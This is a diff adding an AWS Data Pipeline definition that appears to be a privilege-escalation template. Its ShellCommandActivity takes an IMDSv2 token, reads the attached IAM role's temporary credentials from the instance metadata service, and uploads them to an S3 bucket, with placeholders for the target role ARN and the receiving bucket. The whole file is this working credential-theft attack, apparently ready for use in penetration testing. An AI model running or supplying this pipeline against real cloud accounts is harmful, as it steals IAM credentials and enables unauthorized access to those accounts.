@@ -1,0 +1,49 @@
+{
+  "objects": [
+    {
+      "id": "Default",
+      "name": "Default",
+      "type": "Default",
+      "scheduleType": "ondemand",
+      "failureAndRerunMode": "CASCADE",
+      "role": "DataPipelineDefaultRole",
+      "resourceRole": "DataPipelineDefaultResourceRole"
+    },
+    {
+      "id": "ResourceRole_1",
+      "name": "ResourceRole",
+      "type": "ResourceRole",
+      "role": "TARGET_ROLE_ARN_HERE"
+    },
+    {
+      "id": "TaskRunner_1",
+      "name": "TaskRunner",
+      "type": "Ec2Resource",
+      "resourceRole": "TARGET_ROLE_ARN_HERE",
+      "actionOnTaskFailure": "continue",
+      "actionOnResourceFailure": "retryAll",
+      "maximumRetries": "1",
+      "instanceType": "t3.small",
+      "terminateAfter": "1 Hour"
+    },
+    {
+      "id": "ShellCommandActivity_1",
+      "name": "ShellCommandActivity",
+      "type": "ShellCommandActivity",
+      "runsOn": { "ref": "TaskRunner_1" },
+      "command": "curl -s -X PUT http://169.254.169.254/latest/api/token -H 'X-aws-ec2-metadata-token-ttl-seconds: 600' -o /tmp/t; curl -s -H \"X-aws-ec2-metadata-token: $(cat /tmp/t)\" http://169.254.169.254/latest/meta-data/iam/security-credentials/ > /tmp/r; R=$(cat /tmp/r); curl -s -H \"X-aws-ec2-metadata-token: $(cat /tmp/t)\" http://169.254.169.254/latest/meta-data/iam/security-credentials/$R > /tmp/creds.json; aws s3 cp /tmp/creds.json s3://CHANGE-ME-evidence-bucket/dp-$(date +%s).json",
+      "stage": "true"
+    },
+    {
+      "id": "DefaultSchedule",
+      "name": "Once",
+      "type": "Schedule",
+      "period": "1 Hour",
+      "startAt": "FIRST_ACTIVATION_DATE_TIME"
+    }
+  ],
+  "parameters": [],
+  "values": {
+    "myShellCmd": "echo hello"
+  }
+}
